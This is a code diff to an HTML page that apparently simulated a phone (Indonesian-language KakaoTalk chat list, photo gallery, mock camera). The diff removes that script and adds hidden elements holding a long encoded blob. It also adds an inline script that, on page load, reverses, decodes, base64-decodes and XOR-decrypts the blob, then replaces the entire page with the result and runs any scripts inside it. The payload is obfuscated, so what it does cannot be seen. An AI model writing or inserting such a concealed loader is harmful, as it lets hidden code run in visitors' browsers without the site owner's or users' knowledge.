2%wp6DMnpt1cBx34RGB2%jMJytW4Pwnmfk1S7MkpmzsI0oF2%d0akxRuaNMw5ZGwA1Jjia8krSucMEXZAIKMvsYB2%yIB2%SCsG0MjvijQb7iSN5fyo8HYurkLODBXWhWEybu1qBmvB2%kMEIGpq18FziI1XwLNc6wigXQzlRBBLgEFprr5Lu8vbubEgKe6YMY4IIlVsAeTcvlOC0cZUQYwOy167EeWb2ymodgow1CWRYbCVBw6l0g2YqrENXGFEGExQF2%S7kuIT885uRAq4pjxA2uo0QtKNKq1DqQZm0VIUS5hltmbtagRZJmWwxWaB2%LJBtPS918GOycghqS0cZUQwCIIZLF2%RSSK6rnobgI2mXDDc2UHU5qxipDPoqFNNB2%RWBlWG7bu1qBmvB2%kMUYiNF2%l102nZADB2%LNcQcToYInhRxRFzww9ja4Ly4LJwWQxNqqePFpIS1ksC2zf4VqD9VsFQYwOYZr58HHJ3zGpLJZgnmHXP7iQM4v0wpDLCGBNEHQVShmV2au1qpUs0MuRFW964EQkqtQAzF2%df3ESpHljmc1xC2U1urv9ZtN7MubEifiKfP19NVxgsTWyaphqR8NcFZF1OUcF2%sHB2%CYK4ZILtNijG2fc2WCM4v0wBhB1rENXGlOd0iVnaOzB2%gSB2%3Z6AF2Jq8BEnnZADB2%LtWhQHB2%fpDhABBHB2%JwF2%1utPuEPejvEiYbeNmcobUEgqKWjbhUqQmZ9BQwRaXofqVqGYB2%6z4LJ6wuaHGJeGHEpql50WIwvQeXGFEGsDWc2vxqpH83RaGJXp51wAnnZgJlKNI6MmB2%PwXmRBhB7I36mbtagRZJqF2%B0dKLOBQZNHplF2%ILSdgdeC0cZUQYwOy1qvG6nbz6TB2%MYcklSHXPrGVJpqh1YHLoqENXGlOdsCSgaOzB2%gSB2%3ZKHFyIq6pEnnZADB2%LtWhkjuEVylLRkT8Fx8uu9LucvcjvEiYbeNmc4PWhB7Sr2f2FeG5M8HfB0OYZr5WrmSla2sdhIymXCDGmyTLx6k9oDLoqENXu3SGoCE2mKhvgCsB2%MB2%SIKF2%u1cBx3QhHB2%jcP1hHF2%FYnmfkVQplxB2%m3oavwB2%erWEiYbeNmMZbGEw8f33NhU6R5oJXdsgNVt76bfWbzOj7GVY1rjTARq2CBMF2%39dTIleUOayVHLYTV7uB2%2n12sz4uRFW964EQkqZwQseJG6YypKRzlRpDLmhVrB2%aofy5rZzB2%lmY7bZU44ZcsEsbSjfthvSvdJCUlUeVJPtXmibB2%6z4LJq87WzFZnSSC5PypsHY4nRfTH1SGU3F5v62k8SF2%31B2%S1rdrn1E2ltRSzeJOuFS6eU30qw1SvBhtmbtaKNuP4DwyXq6dMYoPHBkrBmjfsMvS6JsAdgEdb8P6WfhY1zmoPoYxjiXSUPzCNp6k0EEYl7BfXGFEGERB22F2%kk8C8B2%kvEJTptmVE2n1FDwe4I3I25J0XmRBhB7I36m3sMwo6LjHF3QGKfJR9ZdQlrGHmO2AuHw5tBQ01OQYB2%va2ibB2%u3rM88lyiTSRLiTYBv0wpDLCeBNMilQD12FB2%vOmlQj6rFqRFCNt0pFn9JkQr2pI9d26LY3lKlRQ1dB5yW4ZysvexSgyVvePe1dMGYBrdyTdvVKGxN9AfR0OD9rsOB2%CNzOz6ZksjmF2%iXTvSSP5fiwhWaB2%XAfNSBXBx3FivB2%knUi9q1B2%SIit5fEFnnZADUncNp1W7KdmgA5hBpdhB2%pW5ZysvexSgyYrOcf1tIG816D7nOB2%duB7RdUcMEaZMv5FB2%Xcw6zpF09l0K3RfbCRMQOnF2%MHehnheWPARGsDW2au1At3ts4B2%HQ3ps4EAl1ckWB2%jsI1B25JQzlRBhB7IXryi5Ly8vbwWQyKKbNWgdKTNErVuTetpuS0cZUQYQED9LtbfGasF2%XtLJ5izyHSdXzCetrliUnboqENXGFEsASUkPqk48CF2%z4B2%QanJs1gU1rk0XB2%rIIrwisYE30D8FR7gltmbtaKVqZzOlmYzfYEttLDRkF2%Jjia0orSu8dBU9EbYZr5WrGYUWSsOwtljaHDGSzSJp6m993bpbAZXqEVPl2H2yF2%jrwi7tp6DIit51wAnN1FD765N9NGF2%HFn2UglU1gltmbNQKNuP4L0xWmKeBE5bU1EqSjia9krSuM8HfB0OD9b9b7DO7rm7GBoinOGDGWTSAFbkwFGLmXQfEPQVQVDW2au1A1jvB2%MB2%SiOs9lkBn9JFR5uZNtFCF2%EsX0RBhB7gltM3sMw86LjHVzCB2%qZBgcKJpkF2%SDnOsgKYv45QdI1YdIB2%6bLmMF2%j24Rp9lqq3TcemBM4v0aFSJ6fUOfOQUQtjQlP7nuEC7zErDMrYq3xAnnZADB2%jF2%az4X7OYG2T0xCzow9watLpIfcwuE0IefNW4sIC5VsQCnOsgqS00rSIZ1IY5utHrme5DnqPwcm2WDDcemBMQdiwNGehbQfVjxQP1mV2au1qp04B2%gF2%EYj891YBzmEEDlDYNuJW7JQTjC01QvFxuoG5Is8vP4PRzUCaNWUsJKxVrbSjO3hqH8BNGCtwfZMvrYrGYB2%6TyhVN29bWRPfzTAJ7lwByenbgcFThRJZDDuPqgqtH87d6DBDp5vs10rAkX7S4P6cDB2%LYGwe4lBh0R9naYOttvaqOw3Y3PPeE5Melkqf3nMB2%lOH004AfpEdbYbvWF2%SLF2%Dn7Egdn0uDDcemBmMq0rNzPl6BbSXQHLMjC3Dr1wJT8yxKCIOo5ll0zqlEX7Cof6wCqK5hyRtgV6pQ4pipa6tffiux2VPaYFRNMGch7CbmO2wvAz5NFHtwbWkPoWHDYsvXrccc1pWWSOnmBM4v0adGLzO0fZjBXLYDUkfKgqpH7x9KBLjdv1QEzB2%o0SwLtIF2%p35C4C2BUFV1gltmbNQ94bJqnVhM6LcYFpaO41vECHIB2%duB7RdULZwcI8uqRSGYx7mpZYI2mXDD2qjBXcfmB2%MHYleEPFDhRGEiC5rampAW5B2%YqBJb566xV21gADsepJ1RmsFQm0D4hB3ow8oGYJtFvbmmhhYTLcaN9LcMkrXKCNsgqS00LDQ0hfWkPqWDnLxf3tKo9llCHSROjXJpq0rojftzxefv0XW5nC4au1qBGljNB2%SIiNzukk0ogEDkz5PzhX6YsH1UQ1CvBw8yatag5rPjH2kAabIdwZfDZ1tB2nbidOD0cZUQYwOy167CKTJqPj7DpdmwWjFOjiSD1r0wpDLoqkHMGEEcMHDyF2%agn5y9zNB2%SIit51YyhF2%Y1GB2%jMI7tGqKRzlRBBLgow8yi5Lj4LJwaQzMB2%KOCttLK1kF2%SDnOsgKYv8MFcBkNdgF2%raSSKB2%SiuKQMi1yHScemBM4v0aFGLnrRcFF2%FEGsDWcy8iqBmvB2%kMUBq4ox510lsQA2DYMsxC7DgH2CAhXrlkt8vZJ0oechak2dK6ZD59ZGwgF2%SDHE3AvGsYYUAYQIfgF2%rS6SIu7z4LhI2mF2%xFEfDFZ4PykI3ahF2%AfXGFEGsDWc2vj6Y3rB2%kF2%GJF2%p51wAnnZgJlzZNF2%tHF2%PYnmUM1Rrtgt8LIJloOcsiQhBCKfY9sMMxgF2%SDnOsIYUmJdBeNEeYxatbB2%CN3PTrMEMlnWDDcemBMQdyo8HYurkLODBXWhWEybu1qBmvB2%kMEIy5pwRUkjQVT9yNc6wCqg5hyRBhB7IXroOpLkcvdjH13Xq6celdMJxgF2%SDnOsIYU9sNFed0aVtr7EuiNB2%SypF09l0K3RfbCRM4v0wpDLCGVPFzVHOkWGgbOz5Uz96JaGFq4ox510lYADB2%LNc6YwsDZm0VIUS5V1uuT4K24reqewxLaebc14Zc41uWKSduhqS0cZUQwCYYJPtXmibB2%6z4LJq87WzFVKmFc8u08JGf4K1IfB2%RWLtjQB2%LrkjcjvlNB2%BE3prmJAnnZADU3te6ETtXliiM1wGmU0q7v8d9N6IB2%bVlFvPKREoebEx4P32JxU7VpoITNshJFt6B2%LfXfjOiF2%WVZx7jSEBq3GRMB2%ztdSM1qENXGFEGsjcyT7lJAmvB2%MB2%SIiNzoERg6tREjF2%cbnETtXliiM1wGmU0q7v8d9N6IB2%bVlFvPKREoebEx4P32JxU7VpoITNshJFt6B2%LfXfjOiF2%WVZx7jSEc2WCM4v0wBhB1r0LZTBVCJHE2yfglwCB2%sZaHHjdF2%lwghz40S3eJO6cDuK5y3FQ1TshVrjK4PsEfbhqAiCjqeFhsLVNkrSviOpxF2%AmdsAeYwOYZLzLq2e7DHrFgowj63QOPTVMUOgF2%Y3YL7heSPgQThHWsqqmjYivlNB2%BEHJo4EA138FQ5yNc6wCqgl2lRBhBRMk8oOYJy4LJtKwxSO6eFBtaDdUsASSasMrD6JsHCZQIIcfpTSSKyPjpAcsiyaGDcemBM4PB2%rJiI5qkLfXAVPxWVz3am4QT7B2%gfGHTZqWhl0iQlXrGJcgk24FY2wCARHB2%ZRB2%oaNcsIF2%dluEiYbeNMYLfN9UseKjO2EF2%C4dsAZJ0ODZq5MHiL3z2qYUIgjmnScynXchB2%wwBCeg3QfSnBEdMGCgev1whi66pKHIit51wAnN1FD2KYK2tmpKRzlRpDLmhVryi5K0weczaQwZbOcCNdKGYxpTyjaF2%FuD0wcUthkfcIF2%reGBYB2%6z4hVN293GXOeGHYtbg2w3YlB2%gee3BRTRHWtB2%enkki8z4B2%QanJs1gU1rk0XB2%rIIowisPon3dQ0U0hV7mPpJicfbq2RhLOrdDpdfHxg8XyDeltF2%AippAFVEdewKqZ6DNrz34LhI2MjGDHODSJx6kgkmYpjBYXukQJd3F1vugicy9ytKDBD56l1EyqJVR1CZNtFCqRQj1RxBS0xg4zSpag5rPJbBiDLF2%OMYoPSVUvTCSdsMrDxBsHcpkeVJeqYqmesHHsZ09mm7GDYLiSO9bg54nNmXAYDTgUGsDW2y8iqtH77dbBBfpt1YhzoUlXrGJchkm5Fo3lLRFSudB5h2ZKhwvP4vFiCTLcI5MKExQ5GmDapBOB9d5SCl0dXUv5N7TKsv3qFEM28HmQTHiBX5PnF2%4Ge9jANXGFEsYGWtOKmjwC77daBdjNF2%7NU1zckXxGZNB2%FCF2%SE3wRtkBp1B4p6Jch4rPjvkoFauLJJNKIxA5cB2%zc4lOG7RNFUtwbAMvsWHXa1DnqHUY1ufWTKfGHeFrnF2%kHLzrUdXGFEGEhcrbu1qBGllcqDbn5r51U1zgUTB2%j8N0VG4esH2cM0CvZRB2%gutPpUPfmyRhYbeNMw5Zscx6cHmO2wvAz5NFYtgfW8vqWrGYB2%6z4hNJg2GSHc23QWdbg95mYnzANXGFEGsjctC6n4US7zAbBJvo55AU3uQVbB2%7dM5VGF2%PI22UgnB3oV5oeZGgF</p>
+  <p id="PFRL24czeC8" hidden>vasWiiYrB2%NllB2%ZDNUuXOAOsQqH6h9NdN0bL8elVuSD1DnqHoO2qjXSITzXfNF2%l8oGfpfENNiAXPZXGwvugk8CB2%B2%MB2%SIit5fcRlz4VSqB2%dfy4X6cQTjD8lS0thtmbtag5LF4L0zauOOE4sJQxA5W6zbjpfDF2%RNESZwOYZr5WD0em729ZhIg2WCGc2XQCdrl0sHfoqENXGFEsAiCzLLmvMivkArBNz4r4k03moEXB2%LNc6wCqg9y0YIUQ7I07nqpOzcvejvEiYbeNmc4LQ9l7CHmO2wvAz5NFYtQdRsv5WrGYB2%6TyQBsj2XSHc2nUEl7m1IXImPQeXGFEGsDWc2r1zQS88NB2%SIiNzfEFn8ZBDkzZO95X6HQDzRlkQ0phtqr5J0YvPjvEiyvbNXQMKEFArXSDajpuSuA9HZxlcLsrvZiCYl7TsOwtnnB2%iFWemCJxan28nbyClPX2lGGsDW2yMF2%3AmvB2%MeYTOJt0hEn9NUQ7q5MpFiB2%FgH2SAhB7gltmzfck0KKwv1mbbB2%LH9sJLFwsAWjbhUqS0cZUQYQEDZ68PjiJt2z4RZcnje2SRqCVJp639pDLoqENXu3CDJCTvSqzpBGp6Z6HdX5645V2zsQAB2%LNc6wCqg9ChXQ1Qt0RtmzsP4svaubg2dKLOBw5ZGwgF2%SrVIotLXncoQTYQIKMvoEWiIzOXsOwd1rXDDcemBMQdy5JSPmqEOHGFHWsDVm6B2%locC7B2%kPDKXts6Nk2qtkX7aYf3wCqKRzlRpTHyokpobtZ1tKLjfUnNTfNAkocUQwvQeDasIbD2pZFRN0cVtPtT6Tbz6z4LhI2mF2%xFLa3FdorwzpjNvjQOaPQVSZTV2au1qBmvUgvQaB2%M61AQhnpAGB2%7dYy0m6NY2lLBUSpxRF2%leJKtNrPjvEiYbB2%HXUZdXIgF2%enGK9gqRsYIQQowKJdq7XiyJs7TB2%Z0sjp2XARemBM4v0wBxNsnlIEG0AFsjQkPKglgyswx6Hc3Ip4EAnnZADB2%LtWhgmucZihDNhBhYRB2%yK4PiM7MjvEiYbeNmcobWgB8Sz3IsQqUmYYUcExIJ57pU2iMB2%SSsOwsi</p>
+  <p id="PFRL24czeC9" style="display:none!important">peXAOLCRB9739pDLoqENXu3CP4SS4au2zBmsmEvWISd8t0BlmQ0SsKtaup25ZkTxUI1S6V1umbtag5rPJDlmKF2%PLegNZGYBrXKzdtV6R0cZUQYwOy167G7nbB2%KD9dhI12PSHcuGEYYF2%ky0nfoClZSXhQJlXV4P6k4cyszMB2%SIit51YyhuNRHwLNftoDqGRSgABhCtwkvnSZLy4LJ32wxLuB2%eJldNBFw8SDnOsgqSewoQEYhedQa5WDnM7jGrDUoljCnXbr2CM4v0wpDLCGlIEeECVkyW2yPmvUC755uRIit51wAnN1hS4ScMikzqK5C3fklS2Ultmbtag5LF4rFkOHPca85Zc8x8Giyf4V6R0cZUQYwOy16oP7Xe8bC4LJpyrHGVZPzCB4v0wpDLoC2LEeBVD1SH1aOzB2%gzB2%q5uRIit51wAnN1BSqbMZB2%9zqK5C0f8FVvtwu0OpLyEPfubEiYbeNMwZTdgU7EPmKF2%sqSuUMFURFdas76WrGYB2%6z4hN5z3TSHYfXBMQOw9ZXamvAZayFEGsDW2aOF2%xJHr8JfXZut5vAU2pcEXzF2%Nc6wCqKRTvKdwFqkk82Xta6lPfubEiYbeNMwZTdxwgQvDatxOSpINHV50bVdvsX6yGyP3tDgI2mXjJ2qjBM4v0aFCeg3QfbHlCDZXHB2%XahnJT8yxKCIit51wAnN1RH6u8Mo82qK5C3CE1S2UB5jK4Zt5rPjvEiYzsLb8YIR007RDHIi1B2%DmBNXdRlfMs76WrGYB2%6z4hNpzxHnGJGXBMQul14WelfUeFTBRLYDW2au1qBGllsfWbqMok8An9JFV7aYf35X7ekjmRBhB7gltM38LkkqezF2%wiYzF2%ZJhdNJ508fKyf4V6R0cZUQYwOy1q8QunJ7vH4LJ5nkiDWTjCQBMLg14WIlqENXGFEGExQiC6xsUyB2%9MeUPr56x1U2vsQQseJJ3ECqKRzlRBBLgkB8B2%DJfm0rP5zgyVv6ZJhsaLwgF2%SDnOsIYRB2%cJFdN0cMY7oe6DYtnGrHQ8lgWDQdnyTBx6lkojJnqENXGFEGExQF2%OvwkBmsucF2%SE2c91AQj05QT8WpI6YDB2%FY20aM1R5V1umbtag5rPJDVgKXF2%OMAZdU4hF2%eX2KB2%gqRsc4QYcUefQu5MjTJoH3qGVI2mXDDceGLXwOl18XbtnENNOQVQRHE7iamB2%Qz685uRIit51wAnN1RT4qsNso2qK5S2eQkUupxurbtag5rPjH2kbSvINh4IFwA5AWjfB2%dOC5UMFStkeVtr5WrGYB2%6TyQ15mB2%PnSaTmBWoKlF2%kWI6F2%gdaDRHLsDW2au1qpUpuMPXem5F2%2wgh1MkTzOZf3wCqKRzlRpTH55Eplepfj5LJx6AzKm6dBItID5Vuf3nOsgqS0c5eLchfaAF2%pSmGYkqWpEsd1oCXSODyCB4v0wpDLoC2LAKkVRoXS1aOz4UC6xtqRG35ontUkqZADB2%LNc6YwsOcyjJZ1F4gFroO5LykF2%MuvEiYbeNMYLfHh05EnmKvgKUF2%lNGctgNYZr5WrGYUWSpS1Zwl2yDc2XFBoqi14WIlqENXGFEGExQgGvk8VHq9MeUaWtstlEyqtADB2%LNc6wigRxShCJAQqslt8LoMloB2%MuvEiYbeNMYLfX8k5QazevgKUzltHCJFaVRB2%oSizL8Pj7LhI2mXDD2y3QIlulg53LoClZSXhQJlXV7au1qBmvB2%kMUJ7pF2%zph2kZgFsF2%NPF2%JW6akjmRBhB7gltM3MLmgPel2wiYzfeJJtJWFw8SDnOsgqSew4FVdkfONf5WD3J8Pj7LhI2mXDD2ynXcxu0qhWIlqENXGFEGExQzX6l6MT8wxqBISdt0B000g0QdKNf4Mm5Fk1lC41T6pA1yOJAi5rMh7AzXWYNNV9IH9UrTOBOsQKG1tNBXNUSVlPqZegBN7z7Oscm2a2QSjySBc7hwByYmXQeayFEGsDW2aOF2%xAm6xxaGSit51wgtoxADjF2%cbnETtXliiM1wGmU0q7v8d9N6IB2%bVlFvPKREoebEx4P32JxU7VpoITNshJFt6B2%LfXfjOiF2%WVZx7jSEBq3GRMB2%zwpDLoqENXuHRK5WGwPqkqRj95p6BIS9ohhV2rcEXB2%DZJShX4tQzIxLtBoZx8tmpHg5rPjvEiYzMKREoebEx4P32JxU7VpoITNshJFt6B2%LfXfjOiF2%WVZx7jSEBq3GRMB2%ztdSM1eVKKyUDbYSRruF2%y313oj4vVVW8B2%oEBntlADB2%LNcQIT7G02wCwgB7IHqya4Iy0fbsfFiYzMaMw5ZGYS5VTicrFuBzcJTQMkdd4vsY7TJtF2%3tKws1yuXSRLiSppKn1cXerXAcZWgXDZXD1nqkqBmvB2%MB2%SiOo58MHln50TqO5M6EHqKRzl7tQAvBR8vqZbgRqPkDg2ZKqMMM4ZBcErTSTPsU7VpcJFdN0csIF2%oAuyMB2%Oy4OUcnuGmAILSVNp6k0QDemF2%QeS3RdSVXH7PbllQCsq1qDF3Yp6hEnnZADB2%LtWhUyrYJmmU01Qzxwunq5PisPckPUxdKLXYlNIIkUuTKSd4ttB1RtHcZgJYNF2%qTKCF6vXtKsN20SnWcemBM4v0aFGLxjBYXGFEGEhRib7n4MS7iMB2%Sia8o5hV1zkAEX67E60G5fYn0F2%4ABB2%Rh4vK6Ln8vbhbF3AOaYB09MHhkF2%XyjblxvV0c5eOQQNTUF2%oemCYwF2%nreAM2taXRJbjBN5Pg14maprEcZDRXLR3G2a7gB2%US7B2%Y6Acjtswtmn6JlQ7aoP19GqIpH2YQkVypQ91OpLiN6euqgxYfaYJF9eGwA1MLHajReB3pJFdN0cMs7pCB2%SL8OypCgo2nOHFaHHQPwF2%zkQXa8TweUHlEURHF5X62v0yB2%2dbSV25q0JEnmIVSz6Mc6YgtIViiUw1R4twuqe5I0cPcquEhQKbcFtsaD90tEWjfxAuHw5tBSsxbWMvsYWyIB2%yztZcMixCXRKX2GJN7kB2%oTb8F2%QeLGFEsUiWuuOkB2%UDvjcrDbr4p99EnmIVSz6Mc6YgtOUn0ZwALlol4uG5Isw7ImaQzQKLONhsJCxAF2%cWDOx8OB1tdUct0bQoKzIbSLqb34Ogdgya3QYbmG</p>
+  <div id="IZiz2MtgwZ" style="display:none">9i0IKyAOhwrA7hzoiZmeqlTxBb=ix</div>
+  <div id="HK0nga" style="display:none">xKfCHP7XQ1VMnXBTiV=KY94H=VW5Ys4/Th0FubZxv3NczRjMe4UHR8qTQ</div>
+  <span id="xE3MOZL30" style="display:none">xKXpiZ5BSBB/l</span>
+  <span id="xE3MOZL31" style="display:none">02BQDEjlTXQy7CPsmaNm7Mt+I7IwKOC</span>
+  <span id="xE3MOZL32" style="display:none">kr2gR/XqDXxgT+</span>
+  <span id="xE3MOZL33" style="display:none">AiAUPUtkCOezvuqXAv1</span><noscript><div style="position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,&quot;Segoe UI&quot;,Roboto,sans-serif;text-align:center">This page requires JavaScript. Please enable it and reload.</div></noscript><script type="text/javascript">(function(){
+  var PezhPQ='251b874c4d5704f34657c51b709738782fc47917998c31fd';
+  if(window[PezhPQ]){return;}
+  window[PezhPQ]=1;
+  
+  function vR3Wdg(){
+    try{
+      var d=document.getElementById('c2eu00Y');
+      if(!d){
+        d=document.createElement('div');
+        d.id='c2eu00Y';
+        d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
+        d.textContent='This page could not be displayed. Please reload the page.';
+        (document.body||document.documentElement).appendChild(d);
+      }
+      d.style.display='flex';
+    }catch(e){}
   }
+  var WesCe=[],C0,BQ,R7j;
+  for(C0=0;C0<10;C0++){
+    BQ=document.getElementById('PFRL24czeC'+C0);
+    if(!BQ){vR3Wdg();return;}
+    WesCe.push(BQ.textContent);
+  }
+  R7j=WesCe.join('');
+function AhKnTZGL(s){return s.split('').reverse().join('');}
+function wYhGJjXD(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function iu1au(h){
+  var d,i,nd,tag,a;
+  try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+  if(!d||!d.documentElement){return;}
+  a=d.documentElement.attributes||[];
+  for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+  if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+  var jobs=[],keep=[];
+  var hn=(d.head||document.createElement('head')).childNodes;
+  for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+  var bn=d.body?d.body.childNodes:[];
+  keep=[];
+  for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  var k=0;
+  function nx(){
+    if(k>=jobs.length){return;}
+    var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+    for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+    if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+    else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+  }
+  nx();
 }
-
-/* ===== KakaoTalk (simulasi) =====
-   Foto profil: taruh file profil-renjun.jpg, profil-haechan.jpg, profil-jaemin.jpg,
-   profil-jisung.jpg, profil-chenle.jpg, profil-jeno.jpg di folder yang sama dengan index.html.
-   Kalau fotonya belum ada, otomatis tampil huruf awal berwarna. */
-const MEM = {renjun:['Renjun','#ff9500'], haechan:['Haechan','#af52de'], jaemin:['Jaemin','#34c759'], jisung:['Jisung','#0a84ff'], chenle:['Chenle','#ff2d55'], jeno:['Jeno','#5ac8fa']};
-const pic = k => `<span>${MEM[k][0][0]}</span><img src="profil-${k}.jpg" alt="" onerror="this.remove()">`;
-const CHATS = [
-  {n:'nitip bakwan sayur goceng', m:6, p:'Jeno: yang mau bakwan angkat tangan 🙋', t:'19.12', u:12, g:['renjun','haechan','jaemin','jisung']},
-  {n:'Haechan', k:'haechan', p:'belum dapet cuti jir', t:'18.40', u:2},
-  {n:'Jeno',    k:'jeno',    p:'ban sepeda gua meledak', t:'16.31', u:1},
-  {n:'Chenle',  k:'chenle',  p:'Besok jadi kan?', t:'Kemarin', u:0},
-  {n:'Jaemin',  k:'jaemin',  p:'Oke nanti kabarin ya', t:'Kemarin', u:0},
-  {n:'Jisung',  k:'jisung',  p:'Siap', t:'Senin', u:0}
-];
-$('chatList').innerHTML = CHATS.map(c => {
-  const av = c.g
-    ? `<div class="avatar grp">${c.g.map(k => `<div style="background:${MEM[k][1]}">${pic(k)}</div>`).join('')}</div>`
-    : `<div class="avatar" style="background:${MEM[c.k][1]}">${pic(c.k)}</div>`;
-  return `<div class="kk-row" onclick="toast('Membuka obrolan: ${c.n}')">${av}<div class="kk-main"><div class="kk-name">${c.n}${c.m ? `<small>${c.m}</small>` : ''}</div><div class="kk-prev">${c.p}</div></div><div class="kk-side"><span>${c.t}</span>${c.u ? `<span class="kk-badge">${c.u}</span>` : ''}</div></div>`;
-}).join('');
-
-/* ===== Galeri ===== */
-let g = '';
-for (let i = 1; i <= 9; i++) g += `<div class="thumb" style="background-image:url('foto${i}.jpg')" onclick="openPhoto('foto${i}.jpg')"></div>`;
-$('galleryGrid').innerHTML = g;
-function openPhoto(src) { $('viewerImage').src = src; $('photoViewer').style.display = 'flex'; }
-function closePhoto() { $('photoViewer').style.display = 'none'; }
-
-/* ===== Kamera (simulasi, tanpa izin kamera) ===== */
-let frontCam = false;
-const CAM = {
-  back: 'https://assets.mixkit.co/videos/preview/mixkit-hands-holding-a-smartphone-with-a-green-screen-42289-large.mp4',
-  front: 'https://assets.mixkit.co/videos/preview/mixkit-woman-looking-at-her-smartphone-in-a-room-42867-large.mp4'
-};
-function toggleCamera() {
-  frontCam = !frontCam;
-  $('cameraFeed').src = frontCam ? CAM.front : CAM.back;
-  $('camStatus').innerText = frontCam ? 'Kamera Depan 🟢' : 'Kamera Belakang 🟢';
-}
-</script>
-</body>
-</html>
+  var ieJO,jsb,MCnd2s,GQD0o,oiu94;
+  try{
+  R7j=AhKnTZGL(R7j);
+  R7j=wYhGJjXD(R7j);
+  ieJO=atob(R7j);jsb=ieJO.length;MCnd2s=new Uint8Array(jsb);
+  for(C0=0;C0<jsb;C0++){MCnd2s[C0]=ieJO.charCodeAt(C0);}
+  GQD0o=Uint8Array.from(atob('Jke8LBXG+Khrwx6eQEr2xpZ4GyYwcbcUaogMGlDy3iw='),function(c){return c.charCodeAt(0);});
+  for(C0=0;C0<jsb;C0++){MCnd2s[C0]^=GQD0o[C0%GQD0o.length];}
+  oiu94=new TextDecoder('utf-8').decode(MCnd2s);
+  }catch(pW){vR3Wdg();return;}
+  function paUhG00(){
+    try{
+      document.open();
+      document.write(oiu94);
+      document.close();
+      return;
+    }catch(ct){}
+    try{function iu1au(h){
+  var d,i,nd,tag,a;
+  try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+  if(!d||!d.documentElement){return;}
+  a=d.documentElement.attributes||[];
+  for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+  if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+  var jobs=[],keep=[];
+  var hn=(d.head||document.createElement('head')).childNodes;
+  for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+  var bn=d.body?d.body.childNodes:[];
+  keep=[];
+  for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+  for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+  var k=0;
+  function nx(){
+    if(k>=jobs.length){return;}
+    var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+    for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+    if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+    else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+  }
+  nx();
+}(oiu94);}catch(nF){vR3Wdg();}
+  }
+  var L3HO0Dc=false;
+  function xCLcWod(){
+    if(L3HO0Dc){return;}
+    L3HO0Dc=true;
+    paUhG00();
+  }
+  function Xld6s(){
+    setTimeout(xCLcWod,0);
+  }
+  if(document.readyState==='complete'){
+    Xld6s();
+  }else{
+    window.addEventListener('load',Xld6s);
+  }
+})();
+</script></body></html>
